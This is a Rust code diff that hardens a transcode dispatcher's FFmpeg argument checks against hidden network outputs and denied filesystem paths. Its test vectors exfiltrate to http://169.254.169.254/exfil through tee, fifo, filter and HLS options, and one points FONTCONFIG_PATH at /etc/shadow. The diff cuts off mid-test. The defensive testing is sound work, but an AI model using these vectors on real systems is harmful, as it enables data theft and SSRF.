@@ -677,6 +677,10 @@ const KNOWN_VALUE_TAKING_OPTIONS: &[&str] = &[
     "-rtsp_flags",
     "-stimeout",
     "-fifo_size",
+    "-fifo_format",
+    "-format_opts",
+    "-graph",
+    "-graph_file",
     "-overrun_nonfatal",
     "-buffer_size",
     "-pkt_size",
@@ -893,6 +897,7 @@ fn is_file_output_option_flag(flag: &str) -> bool {
         base_option_name(flag),
         "-hls_segment_filename"
             | "-hls_fmp4_init_filename"
+            | "-hls_subtitle_path"
             | "-master_pl_name"
             | "-hls_master_name"
             | "-init_seg_name"
@@ -939,7 +944,7 @@ fn is_file_input_option_flag(flag: &str) -> bool {
                 | "-spre"
                 | "-hls_key_info_file"
                 | "-hls_enc_key_file"
-                | "-hls_subtitle_path"
+                | "-graph_file"
         )
 }
 
@@ -1276,6 +1281,7 @@ fn is_tee_option_file_key(key: &str) -> bool {
         key.to_ascii_lowercase().as_str(),
         "hls_segment_filename"
             | "hls_fmp4_init_filename"
+            | "hls_subtitle_path"
             | "master_pl_name"
             | "hls_master_name"
             | "init_seg_name"
@@ -1347,11 +1353,137 @@ fn extract_tee_slave_targets(raw: &str) -> Vec<String> {
     targets
 }
 
+fn extract_format_opts_output_paths(raw: &str, out: &mut Vec<String>) {
+    let mut scan = |s: &str| {
+        for part in split_filter_args(s) {
+            if let Some((k, v)) = part.trim().split_once('=') {
+                if is_tee_option_file_key(k.trim()) {
+                    let val = unescape_filter_value(v);
+                    if !val.is_empty() && !is_pipe_or_stdio_target(&val) {
+                        let path = strip_file_scheme(&val).to_string();
+                        if !path.is_empty() {
+                            push_unique(out, path);
+                        }
+                    }
+                }
+            }
+        }
+    };
+    scan(raw);
+    if raw.contains("\\\\") {
+        let unescaped = unescape_one_filter_level(raw);
+        scan(&unescaped);
+    }
+}
+
+fn is_readonly_file_filter(name_lower: &str) -> bool {
+    matches!(
+        name_lower,
+        "movie"
+            | "amovie"
+            | "subtitles"
+            | "ass"
+            | "lut3d"
+            | "haldclut"
+            | "sendcmd"
+            | "asendcmd"
+            | "drawtext"
+            | "curves"
+            | "libplacebo"
+            | "sofalizer"
+            | "headphone"
+            | "openclsrc"
+            | "program_opencl"
+            | "removelogo"
+            | "afir"
+            | "dnn_processing"
+    )
+}
+
+fn extract_filter_node_output_paths(name_lower: &str, args: &str, out: &mut Vec<String>) {
+    if is_readonly_file_filter(name_lower) {
+        return;
+    }
+    let short_f_is_output = matches!(name_lower, "psnr" | "ssim" | "apsnr" | "ssim360");
+    let result_is_output = name_lower == "vidstabdetect";
+    for part in split_filter_args(args) {
+        let Some((k, v)) = part.trim().split_once('=') else {
+            continue;
+        };
+        let key_lower = k.trim().to_ascii_lowercase();
+        let is_output_key = matches!(
+            key_lower.as_str(),
+            "file" | "stats_file" | "filename" | "log_path"
+        ) || (short_f_is_output && key_lower == "f")
+            || (result_is_output && key_lower == "result");
+        if !is_output_key {
+            continue;
+        }
+        let val = unescape_filter_value(v);
+        if !val.is_empty() && !is_pipe_or_stdio_target(&val) {
+            let path = strip_file_scheme(&val).to_string();
+            if !path.is_empty() {
+                push_unique(out, path);
+            }
+        }
+    }
+}
+
+fn extract_filtergraph_output_paths(graph: &str, out: &mut Vec<String>) {
+    for raw_node in split_filtergraph_nodes(graph) {
+        let Some((name, Some(args))) = parse_filter_node(raw_node) else {
+            continue;
+        };
+        let lower = name.to_ascii_lowercase();
+        extract_filter_node_output_paths(&lower, args, out);
+        if args.contains("\\\\") {
+            let unescaped = unescape_one_filter_level(args);
+            extract_filter_node_output_paths(&lower, &unescaped, out);
+        }
+    }
+}
+
+fn is_codec_params_flag(flag: &str) -> bool {
+    matches!(
+        base_option_name(flag),
+        "-x265-params" | "-x264-params" | "-x264opts" | "-svtav1-params"
+    )
+}
+
+fn extract_codec_params_output_paths(params: &str, out: &mut Vec<String>) {
+    let mut scan = |s: &str| {
+        for part in split_filter_args(s) {
+            let Some((k, v)) = part.trim().split_once('=') else {
+                continue;
+            };
+            let key_lower = k.trim().to_ascii_lowercase();
+            if matches!(
+                key_lower.as_str(),
+                "stats" | "csv" | "analysis-save" | "analysis-load" | "stat-file"
+            ) {
+                let val = unescape_filter_value(v);
+                if !val.is_empty() && !is_pipe_or_stdio_target(&val) {
+                    let path = strip_file_scheme(&val).to_string();
+                    if !path.is_empty() {
+                        push_unique(out, path);
+                    }
+                }
+            }
+        }
+    };
+    scan(params);
+    if params.contains("\\\\") {
+        let unescaped = unescape_one_filter_level(params);
+        scan(&unescaped);
+    }
+}
+
 fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedOutput> {
     let (_, last_input_idx) = find_first_and_last_input_idx(args);
     let mut outputs: Vec<ClassifiedOutput> = Vec::new();
     let mut pending_rel_to_output_dir: Vec<usize> = Vec::new();
     let mut prev_format: Option<&str> = None;
+    let mut prev_fifo_format: Option<&str> = None;
     let mut i = 0usize;
     let mut after_double_dash = false;
 
@@ -1377,13 +1509,16 @@ fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedO
     let handle_positional = |outputs: &mut Vec<ClassifiedOutput>,
                              pending: &mut Vec<usize>,
                              arg: &str,
-                             fmt: Option<&str>| {
+                             fmt: Option<&str>,
+                             fifo_fmt: Option<&str>| {
         let is_null =
             fmt.is_some_and(|f| f.eq_ignore_ascii_case("null")) && is_null_discard_target(arg);
         if is_null {
             return;
         }
-        let is_tee = fmt.is_some_and(|f| f.eq_ignore_ascii_case("tee"));
+        let is_tee = fmt.is_some_and(|f| f.eq_ignore_ascii_case("tee"))
+            || (fmt.is_some_and(|f| f.eq_ignore_ascii_case("fifo"))
+                && fifo_fmt.is_some_and(|f| f.eq_ignore_ascii_case("tee")));
         if is_tee {
             for target in extract_tee_slave_targets(arg) {
                 push_classified(outputs, target, OutputPathKind::CwdRelativeOption);
@@ -1411,8 +1546,10 @@ fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedO
                 &mut pending_rel_to_output_dir,
                 arg,
                 prev_format,
+                prev_fifo_format,
             );
             prev_format = None;
+            prev_fifo_format = None;
             i += 1;
             continue;
         }
@@ -1432,8 +1569,31 @@ fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedO
             i += 1;
             continue;
         }
+        if base_arg == "-fifo_format" {
+            if let Some(val) = next {
+                prev_fifo_format = Some(val);
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        if base_arg == "-format_opts" {
+            if let Some(val) = next {
+                let mut opts_paths = Vec::new();
+                extract_format_opts_output_paths(val, &mut opts_paths);
+                for path in opts_paths {
+                    push_classified(&mut outputs, path, OutputPathKind::CwdRelativeOption);
+                }
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
         if base_arg == "-i" {
             prev_format = None;
+            prev_fifo_format = None;
             if next.is_some() {
                 i += 2;
                 continue;
@@ -1456,6 +1616,32 @@ fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedO
                 "vstats.log".to_string(),
                 OutputPathKind::ImplicitCwdLog,
             );
+            i += 1;
+            continue;
+        }
+        if is_any_filter_flag(arg) || base_arg == "-graph" {
+            if let Some(val) = next {
+                let mut filter_outs = Vec::new();
+                extract_filtergraph_output_paths(val, &mut filter_outs);
+                for path in filter_outs {
+                    push_classified(&mut outputs, path, OutputPathKind::CwdRelativeOption);
+                }
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        if is_codec_params_flag(arg) {
+            if let Some(val) = next {
+                let mut param_outs = Vec::new();
+                extract_codec_params_output_paths(val, &mut param_outs);
+                for path in param_outs {
+                    push_classified(&mut outputs, path, OutputPathKind::CwdRelativeOption);
+                }
+                i += 2;
+                continue;
+            }
             i += 1;
             continue;
         }
@@ -1493,8 +1679,10 @@ fn extract_output_paths_classified<S: AsRef<str>>(args: &[S]) -> Vec<ClassifiedO
                 &mut pending_rel_to_output_dir,
                 arg,
                 prev_format,
+                prev_fifo_format,
             );
             prev_format = None;
+            prev_fifo_format = None;
         }
         i += 1;
     }
@@ -1717,6 +1905,12 @@ fn unwrap_filesystem_specs(raw: &str, depth: usize, out: &mut Vec<String>) {
                 }
                 return;
             }
+            if proto_lower == "tee" {
+                for target in extract_tee_slave_targets(rest) {
+                    unwrap_filesystem_specs(&target, depth + 1, out);
+                }
+                return;
+            }
             if WRAPPER_PROTOCOLS.contains(&proto_lower.as_str()) {
                 unwrap_filesystem_specs(rest, depth + 1, out);
                 return;
@@ -1726,6 +1920,12 @@ fn unwrap_filesystem_specs(raw: &str, depth: usize, out: &mut Vec<String>) {
                 if parts.contains(&"concat") {
                     for segment in rest.split('|') {
                         unwrap_filesystem_specs(segment, depth + 1, out);
+                    }
+                    return;
+                }
+                if parts.contains(&"tee") {
+                    for target in extract_tee_slave_targets(rest) {
+                        unwrap_filesystem_specs(&target, depth + 1, out);
                     }
                     return;
                 }
@@ -1923,7 +2123,7 @@ pub fn extract_referenced_paths<S: AsRef<str>>(args: &[S], cwd: &str) -> Vec<Str
             i += 1;
             continue;
         }
-        if is_any_filter_flag(arg) {
+        if is_any_filter_flag(arg) || base_arg == "-graph" {
             if let Some(val) = next {
                 let mut specs = Vec::new();
                 extract_filtergraph_referenced_specs(val, &mut specs);
@@ -2137,6 +2337,11 @@ pub const SYSTEM_DENY_ZONE_ROOTS: &[&str] = &[
     "/run",
 ];
 
+/// Read-only system subtrees carved out of [`SYSTEM_DENY_ZONE_ROOTS`] so standard system
+/// fontconfig paths forwarded via `FONTCONFIG_FILE` / `FONTCONFIG_PATH` remain usable while
+/// all other paths under `/etc` remain denied.
+pub const SYSTEM_DENY_ZONE_ALLOW_EXCEPTIONS: &[&str] = &["/etc/fonts"];
+
 /// Returns a registered transcode app's own state directory under `/var/lib` that may
 /// legitimately be referenced by that app's own jobs (for example Jellyfin reading
 /// `/var/lib/jellyfin/data/subtitles/...` or running with `cwd = /var/lib/jellyfin`, or Silo
@@ -2151,7 +2356,8 @@ pub const fn app_state_dir(app: af_models::transcode_apps::TranscodeAppId) -> &'
 /// Returns `(deny_roots, allow_exceptions)` for an attributed registered app:
 /// - `deny_roots` contains [`SYSTEM_DENY_ZONE_ROOTS`] plus every other registered app's
 ///   `cache_root` and `/var/lib/<other_app>` state directory.
-/// - `allow_exceptions` contains `source_app`'s own `/var/lib/<source_app>` state directory.
+/// - `allow_exceptions` contains [`SYSTEM_DENY_ZONE_ALLOW_EXCEPTIONS`] plus `source_app`'s own
+///   `/var/lib/<source_app>` state directory.
 pub fn deny_zones_for_app(
     source_app: af_models::transcode_apps::TranscodeAppId,
 ) -> (Vec<&'static str>, Vec<&'static str>) {
@@ -2169,7 +2375,15 @@ pub fn deny_zones_for_app(
             deny.push(state_dir);
         }
     }
-    (deny, vec![app_state_dir(source_app)])
+    let mut allow: Vec<&'static str> = SYSTEM_DENY_ZONE_ALLOW_EXCEPTIONS.to_vec();
+    allow.push(app_state_dir(source_app));
+    (deny, allow)
+}
+
+fn worker_deny_zone_allow_exceptions() -> Vec<&'static str> {
+    let mut allow: Vec<&'static str> = SYSTEM_DENY_ZONE_ALLOW_EXCEPTIONS.to_vec();
+    allow.extend(all_registered_app_state_dirs());
+    allow
 }
 
 fn all_registered_app_state_dirs() -> [&'static str; 2] {
@@ -2193,17 +2407,16 @@ fn normalized_path_depth(path: &str) -> usize {
 pub const HOME_DOT_PATH_DENY_LABEL: &str = "/home/<user>/.<hidden>";
 
 /// `true` when a lexically normalized absolute path names a hidden entry (any component starting
-/// with `.`) below `/home/<user>/`, e.g. `/home/alice/.ssh/id_rsa`. Visible media paths such as
-/// `/home/alice/Media/x.mkv` stay allowed.
+/// with `.`) under `/home/`, including hidden top-level entries (`/home/.ecryptfs`,
+/// `/home/.snapshots`) as well as user dotfiles (`/home/alice/.ssh/id_rsa`). Visible media paths
+/// such as `/home/alice/Media/x.mkv` stay allowed.
 fn is_home_dot_path(normalized_abs_path: &str) -> bool {
     let Some(rest) = normalized_abs_path.strip_prefix("/home/") else {
         return false;
     };
-    let mut components = rest.split('/').filter(|c| !c.is_empty());
-    if components.next().is_none() {
-        return false;
-    }
-    components.any(|c| c.starts_with('.'))
+    rest.split('/')
+        .filter(|c| !c.is_empty())
+        .any(|c| c.starts_with('.'))
 }
 
 /// Checks whether a lexically normalized absolute path falls within any root in `deny_roots`
@@ -2515,7 +2728,13 @@ pub fn first_deny_zone_violation<S: AsRef<str>, K: AsRef<str>, V: AsRef<str>>(
             return Some(format!("env {key} contains null byte"));
         }
         let mut candidates = Vec::new();
-        collect_deny_zone_candidates_for_string(val, &mut candidates);
+        if key == "FONTCONFIG_PATH" {
+            for entry in val.split(':') {
+                collect_deny_zone_candidates_for_string(entry, &mut candidates);
+            }
+        } else {
+            collect_deny_zone_candidates_for_string(val, &mut candidates);
+        }
         let source = format!("env {key}");
         for cand in &candidates {
             if let Some(reason) = check_candidate(&source, cand) {
@@ -2553,17 +2772,12 @@ pub fn first_deny_zone_violation<S: AsRef<str>, K: AsRef<str>, V: AsRef<str>>(
 /// Evaluates whether the dispatcher should force a job to `Frame::RunLocal` before starting a
 /// remote worker session, returning a short human-readable reason when local execution is required.
 ///
-/// Checks (in order):
-/// 1. Probe / synthetic smoke-test invocations ([`is_probe`]).
-/// 2. Long-lived or trivial stream-copy/non-video pipe & null jobs ([`is_local_only_pipe_or_copy_job`]).
-/// 3. Generic fail-closed deny-zone scan ([`first_deny_zone_violation`]) over [`SYSTEM_DENY_ZONE_ROOTS`]
-///    plus other registered apps' roots (when `exported_roots` identifies an attributed app).
-/// 4. Output paths lying outside `exported_roots` ([`first_output_path_outside_roots`]), when
-///    `exported_roots` is non-empty.
-///
-/// Network-input checks ([`has_network_input`]) are intentionally kept separate so callers can
-/// apply distinct Live TV / network-input accounting.
-pub fn dispatcher_force_local_reason<S: AsRef<str>>(
+/// Uses the explicitly attributed `source_app` (when `Some`) to derive deny-zone exceptions so
+/// custom-root Jellyfin/Silo deployments referencing their own `/var/lib/<app>` state dir are
+/// not forced local. When `source_app` is `None`, falls back to inferring app roots from
+/// `exported_roots`.
+pub fn dispatcher_force_local_reason_for_app<S: AsRef<str>>(
+    source_app: Option<af_models::transcode_apps::TranscodeAppId>,
     args: &[S],
     cwd: &str,
     exported_roots: &[&str],
@@ -2575,31 +2789,36 @@ pub fn dispatcher_force_local_reason<S: AsRef<str>>(
         return Some("local-only stream-copy or non-video pipe/null invocation".to_string());
     }
 
-    let mut matched_apps: Vec<af_models::transcode_apps::TranscodeAppId> = Vec::new();
-    for root in exported_roots {
-        if let Some(app) = af_models::transcode_apps::app_for_path(root) {
-            push_unique(&mut matched_apps, app);
+    let (deny_roots, allow_exceptions) = if let Some(app) = source_app {
+        deny_zones_for_app(app)
+    } else {
+        let mut matched_apps: Vec<af_models::transcode_apps::TranscodeAppId> = Vec::new();
+        for root in exported_roots {
+            if let Some(app) = af_models::transcode_apps::app_for_path(root) {
+                push_unique(&mut matched_apps, app);
+            }
         }
-    }
-    let mut deny_roots: Vec<&str> = SYSTEM_DENY_ZONE_ROOTS.to_vec();
-    let mut allow_exceptions: Vec<&str> = Vec::new();
-    if !matched_apps.is_empty() {
-        for &app in &matched_apps {
-            allow_exceptions.push(app_state_dir(app));
-        }
-        for other in af_models::transcode_apps::TranscodeAppId::ALL {
-            if !matched_apps.contains(&other) {
-                let cache_root = other.descriptor().cache_root;
-                if !deny_roots.contains(&cache_root) {
-                    deny_roots.push(cache_root);
-                }
-                let state_dir = app_state_dir(other);
-                if !deny_roots.contains(&state_dir) {
-                    deny_roots.push(state_dir);
+        let mut deny_roots: Vec<&'static str> = SYSTEM_DENY_ZONE_ROOTS.to_vec();
+        let mut allow_exceptions: Vec<&'static str> = SYSTEM_DENY_ZONE_ALLOW_EXCEPTIONS.to_vec();
+        if !matched_apps.is_empty() {
+            for &app in &matched_apps {
+                allow_exceptions.push(app_state_dir(app));
+            }
+            for other in af_models::transcode_apps::TranscodeAppId::ALL {
+                if !matched_apps.contains(&other) {
+                    let cache_root = other.descriptor().cache_root;
+                    if !deny_roots.contains(&cache_root) {
+                        deny_roots.push(cache_root);
+                    }
+                    let state_dir = app_state_dir(other);
+                    if !deny_roots.contains(&state_dir) {
+                        deny_roots.push(state_dir);
+                    }
                 }
             }
         }
-    }
+        (deny_roots, allow_exceptions)
+    };
     let empty_env: &[(&str, &str)] = &[];
     if let Some(reason) =
         first_deny_zone_violation(args, cwd, empty_env, &deny_roots, &allow_exceptions)
@@ -2615,6 +2834,19 @@ pub fn dispatcher_force_local_reason<S: AsRef<str>>(
         }
     }
     None
+}
+
+/// Evaluates whether the dispatcher should force a job to `Frame::RunLocal` before starting a
+/// remote worker session, inferring app state-dir exceptions from `exported_roots`.
+///
+/// Callers that already know the attributed `source_app` should prefer
+/// [`dispatcher_force_local_reason_for_app`].
+pub fn dispatcher_force_local_reason<S: AsRef<str>>(
+    args: &[S],
+    cwd: &str,
+    exported_roots: &[&str],
+) -> Option<String> {
+    dispatcher_force_local_reason_for_app(None, args, cwd, exported_roots)
 }
 
 fn parse_hwaccel_name(raw: &str) -> Option<HwAccel> {
@@ -3282,6 +3514,10 @@ fn spec_uses_network_protocol(spec: &str, depth: usize) -> bool {
             .any(|segment| spec_uses_network_protocol(segment, depth + 1));
     }
 
+    if proto == "tee" {
+        return output_spec_uses_network_protocol_depth(rest, true, depth + 1);
+    }
+
     if WRAPPER_PROTOCOLS.contains(&proto.as_str()) {
         return spec_uses_network_protocol(rest, depth + 1);
     }
@@ -3296,6 +3532,9 @@ fn spec_uses_network_protocol(spec: &str, depth: usize) -> bool {
                 return rest
                     .split('|')
                     .any(|segment| spec_uses_network_protocol(segment, depth + 1));
+            }
+            if parts.contains(&"tee") {
+                return output_spec_uses_network_protocol_depth(rest, true, depth + 1);
             }
             if parts
                 .iter()
@@ -3323,12 +3562,20 @@ fn spec_uses_network_protocol(spec: &str, depth: usize) -> bool {
     false
 }
 
-/// Checks an output specification, including FFmpeg `-f tee` syntax (`[opts]url|[opts]url`).
+/// Checks an output specification, including FFmpeg `-f tee`, `-f fifo -fifo_format tee`, and
+/// `tee:` protocol syntax (`[opts]url|[opts]url`).
 fn output_spec_uses_network_protocol(spec: &str, is_tee: bool) -> bool {
-    if spec_uses_network_protocol(spec, 0) {
+    output_spec_uses_network_protocol_depth(spec, is_tee, 0)
+}
+
+fn output_spec_uses_network_protocol_depth(spec: &str, is_tee: bool, depth: usize) -> bool {
+    if depth >= MAX_PROTOCOL_WRAPPER_DEPTH {
         return true;
     }
-    if is_tee || spec.starts_with('[') {
+    if spec_uses_network_protocol(spec, depth) {
+        return true;
+    }
+    if is_tee || spec.starts_with('[') || spec.contains('|') {
         for segment in split_tee_slaves(spec) {
             let trimmed = segment.trim();
             if trimmed.is_empty() {
@@ -3336,7 +3583,7 @@ fn output_spec_uses_network_protocol(spec: &str, is_tee: bool) -> bool {
             }
             if let Some(after_open) = trimmed.strip_prefix('[') {
                 let Some(close) = find_tee_option_block_end(trimmed) else {
-                    if spec_uses_network_protocol(after_open, 0) {
+                    if spec_uses_network_protocol(after_open, depth + 1) {
                         return true;
                     }
                     continue;
@@ -3345,18 +3592,42 @@ fn output_spec_uses_network_protocol(spec: &str, is_tee: bool) -> bool {
                 for part in split_filter_args(opts) {
                     if let Some((_, v)) = part.trim().split_once('=') {
                         let val = unescape_filter_value(v);
-                        if spec_uses_network_protocol(&val, 0) {
+                        if spec_uses_network_protocol(&val, depth + 1) {
                             return true;
                         }
                     }
                 }
                 let candidate = trimmed[close + 1..].trim();
-                if spec_uses_network_protocol(candidate, 0) {
+                if spec_uses_network_protocol(candidate, depth + 1) {
                     return true;
                 }
-            } else if spec_uses_network_protocol(trimmed, 0) {
+            } else if spec_uses_network_protocol(trimmed, depth + 1) {
                 return true;
             }
+        }
+    }
+    false
+}
+
+fn format_opts_use_network_protocol(raw: &str) -> bool {
+    let check = |s: &str| {
+        for part in split_filter_args(s) {
+            if let Some((_, v)) = part.trim().split_once('=') {
+                let val = unescape_filter_value(v);
+                if output_spec_uses_network_protocol(&val, false) {
+                    return true;
+                }
+            }
+        }
+        false
+    };
+    if check(raw) {
+        return true;
+    }
+    if raw.contains('\\') {
+        let unescaped = unescape_one_filter_level(raw);
+        if check(&unescaped) {
+            return true;
         }
     }
     false
@@ -3455,50 +3726,36 @@ fn unescape_one_filter_level(raw: &str) -> String {
 }
 
 fn filter_node_args_use_network_protocol(lower: &str, args: &str) -> bool {
-    match lower {
-        "movie" | "amovie" | "subtitles" | "ass" | "lut3d" | "sendcmd" | "asendcmd" => {
-            for (idx, part) in split_filter_args(args).into_iter().enumerate() {
-                let trimmed = part.trim();
-                let candidate = if let Some((k, v)) = trimmed.split_once('=') {
-                    let key = k.trim();
-                    if key.eq_ignore_ascii_case("filename")
-                        || key.eq_ignore_ascii_case("f")
-                        || key.eq_ignore_ascii_case("file")
-                    {
-                        Some(unescape_filter_value(v))
-                    } else if idx == 0 && !is_ascii_filter_option_key(key) {
-                        // Positional URL containing `=` in query parameters (e.g. `movie=https\://host/a?k=v`).
-                        Some(unescape_filter_value(trimmed))
-                    } else {
-                        None
-                    }
-                } else if idx == 0 {
-                    Some(unescape_filter_value(trimmed))
-                } else {
-                    None
-                };
-                if let Some(val) = candidate {
-                    if spec_uses_network_protocol(&val, 0) {
-                        return true;
-                    }
-                }
+    let positional_url = matches!(
+        lower,
+        "movie" | "amovie" | "subtitles" | "ass" | "lut3d" | "sendcmd" | "asendcmd"
+    );
+    let short_f_is_url = positional_url || matches!(lower, "psnr" | "ssim" | "apsnr" | "ssim360");
+    for (idx, part) in split_filter_args(args).into_iter().enumerate() {
+        let trimmed = part.trim();
+        let candidate = if let Some((k, v)) = trimmed.split_once('=') {
+            let key = k.trim();
+            if is_filter_file_option_key(key)
+                || (short_f_is_url && key.eq_ignore_ascii_case("f"))
+                || (lower == "vidstabdetect" && key.eq_ignore_ascii_case("result"))
+            {
+                Some(unescape_filter_value(v))
+            } else if positional_url && idx == 0 && !is_ascii_filter_option_key(key) {
+                // Positional URL containing `=` in query parameters (e.g. `movie=https\://host/a?k=v`).
+                Some(unescape_filter_value(trimmed))
+            } else {
+                None
+            }
+        } else if positional_url && idx == 0 {
+            Some(unescape_filter_value(trimmed))
+        } else {
+            None
+        };
+        if let Some(val) = candidate {
+            if spec_uses_network_protocol(&val, 0) {
+                return true;
             }
         }
-        "drawtext" => {
-            for part in split_filter_args(args) {
-                if let Some((k, v)) = part.trim().split_once('=') {
-                    let key = k.trim();
-                    if key.eq_ignore_ascii_case("fontfile") || key.eq_ignore_ascii_case("textfile")
-                    {
-                        let val = unescape_filter_value(v);
-                        if spec_uses_network_protocol(&val, 0) {
-                            return true;
-                        }
-                    }
-                }
-            }
-        }
-        _ => {}
     }
     false
 }
@@ -3579,15 +3836,19 @@ pub fn has_network_input<S: AsRef<str>>(args: &[S]) -> bool {
     let mut i = 0usize;
     let mut after_double_dash = false;
     let mut prev_format: Option<&str> = None;
+    let mut prev_fifo_format: Option<&str> = None;
 
     while i < args.len() {
         let arg = args[i].as_ref();
         if after_double_dash {
-            let is_tee = prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee"));
+            let is_tee = prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee"))
+                || (prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("fifo"))
+                    && prev_fifo_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee")));
             if output_spec_uses_network_protocol(arg, is_tee) {
                 return true;
             }
             prev_format = None;
+            prev_fifo_format = None;
             i += 1;
             continue;
         }
@@ -3629,6 +3890,7 @@ pub fn has_network_input<S: AsRef<str>>(args: &[S]) -> bool {
                     return true;
                 }
                 prev_format = None;
+                prev_fifo_format = None;
                 i += 2;
                 continue;
             }
@@ -3646,7 +3908,29 @@ pub fn has_network_input<S: AsRef<str>>(args: &[S]) -> bool {
             continue;
         }
 
-        if is_any_filter_flag(arg) {
+        if base_arg == "-fifo_format" {
+            if let Some(val) = next {
+                prev_fifo_format = Some(val);
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+
+        if base_arg == "-format_opts" {
+            if let Some(val) = next {
+                if format_opts_use_network_protocol(val) {
+                    return true;
+                }
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+
+        if is_any_filter_flag(arg) || base_arg == "-graph" {
             if let Some(val) = next {
                 if filtergraph_uses_network_protocol(val) {
                     return true;
@@ -3688,11 +3972,14 @@ pub fn has_network_input<S: AsRef<str>>(args: &[S]) -> bool {
         }
 
         if !arg.starts_with('-') {
-            let is_tee = prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee"));
+            let is_tee = prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee"))
+                || (prev_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("fifo"))
+                    && prev_fifo_format.is_some_and(|fmt| fmt.eq_ignore_ascii_case("tee")));
             if output_spec_uses_network_protocol(arg, is_tee) {
                 return true;
             }
             prev_format = None;
+            prev_fifo_format = None;
         }
 
         i += 1;
@@ -3728,13 +4015,13 @@ pub fn validate_worker_request<S: AsRef<str>, K: AsRef<str>, V: AsRef<str>>(
                 .to_string(),
         );
     }
-    let allowed_app_states = all_registered_app_state_dirs();
+    let allowed_exceptions = worker_deny_zone_allow_exceptions();
     if let Some(reason) = first_deny_zone_violation(
         args,
         cwd,
         env_subset,
         SYSTEM_DENY_ZONE_ROOTS,
-        &allowed_app_states,
+        &allowed_exceptions,
     ) {
         return Err(format!("denied filesystem zone referenced: {reason}"));
     }
@@ -12627,7 +12914,7 @@ mod tests {
                 &[("TMPDIR", "/var/cache/silo/af-tmp")],
             ),
             (
-                "env colon-list targeting /etc",
+                "env colon-list targeting /etc outside /etc/fonts",
                 &[
                     "-i",
                     "/media/Movies/x.mkv",
@@ -12636,7 +12923,7 @@ mod tests {
                     "/var/cache/jellyfin/transcodes/out.mp4",
                 ],
                 "/",
-                &[("FONTCONFIG_PATH", "/usr/share/fonts:/etc/fonts")],
+                &[("FONTCONFIG_PATH", "/usr/share/fonts:/etc/shadow")],
             ),
         ];
 
@@ -12767,5 +13054,660 @@ mod tests {
             &silo_allow,
         )
         .is_some());
+    }
+
+    #[test]
+    fn rereview_r3_f1_network_vectors_force_local_and_fail_worker_validation() {
+        let vectors: &[(&str, &[&str])] = &[
+            (
+                "-f fifo -fifo_format tee with network slave",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-map",
+                    "0:v",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "tee",
+                    "/var/cache/jellyfin/transcodes/ok.ts|[f=mpegts]http://169.254.169.254/exfil",
+                ],
+            ),
+            (
+                "-f fifo -format_opts with network hls_segment_filename",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-map",
+                    "0:v",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "fifo",
+                    "-fifo_format",
+                    "hls",
+                    "-format_opts",
+                    "hls_segment_filename=http\\://169.254.169.254/seg_%d.ts",
+                    "/var/cache/jellyfin/transcodes/ok.m3u8",
+                ],
+            ),
+            (
+                "-vf metadata file= with double-escaped http URL",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-vf",
+                    r"metadata=mode=print:file=http\\://169.254.169.254\\:80/exfil",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-af ametadata file= with single-escaped https URL",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-af",
+                    r"ametadata=mode=print:file=https\://169.254.169.254/exfil",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-f lavfi -graph movie= with double-escaped http URL",
+                &[
+                    "-f",
+                    "lavfi",
+                    "-graph",
+                    r"movie=http\\://169.254.169.254\\:80/a.mp4",
+                    "-i",
+                    "dummy",
+                    "-c:v",
+                    "libx264",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-f lavfi -graph amovie= with http URL",
+                &[
+                    "-f",
+                    "lavfi",
+                    "-graph",
+                    r"amovie=filename=http\://169.254.169.254/a.mp3",
+                    "-i",
+                    "dummy",
+                    "-c:v",
+                    "libx264",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "-f lavfi -graph_file with http URL",
+                &[
+                    "-f",
+                    "lavfi",
+                    "-graph_file",
+                    "http://169.254.169.254/graph.txt",
+                    "-i",
+                    "dummy",
+                    "-c:v",
+                    "libx264",
+                    "/var/cache/jellyfin/transcodes/ok.mp4",
+                ],
+            ),
+            (
+                "tee: protocol with local first slave and http second slave",
+                &[
+                    "-i",
+                    "/mnt/media/x.mkv",
+                    "-c:v",
+                    "libx264",
+                    "-f",
+                    "mpegts",
+                    "tee:/var/cache/jellyfin/transcodes/ok.ts|http://169.254.169.254/exfil",
+                ],
+            ),
+        ];
+
+        let empty_env: &[(&str, &str)] = &[];
+        for (label, args) in vectors {
+            assert!(
+                has_network_input(args),
+                "has_network_input must return true for '{label}'"
+            );
+            assert!(
+                validate_worker_request(args, "/", empty_env).is_err(),
+                "validate_worker_request must reject '{label}'"
+            );
+        }
+
+        // Benign local filter with `file=` and local `-graph` movie stays non-network.
+        let local_graph = [
+            "-f",
+            "lavfi",
+            "-graph",
+            "movie=/mnt/media/logo.png",
+            "-i",
+            "dummy",
+            "-c:v",
+            "libx264",
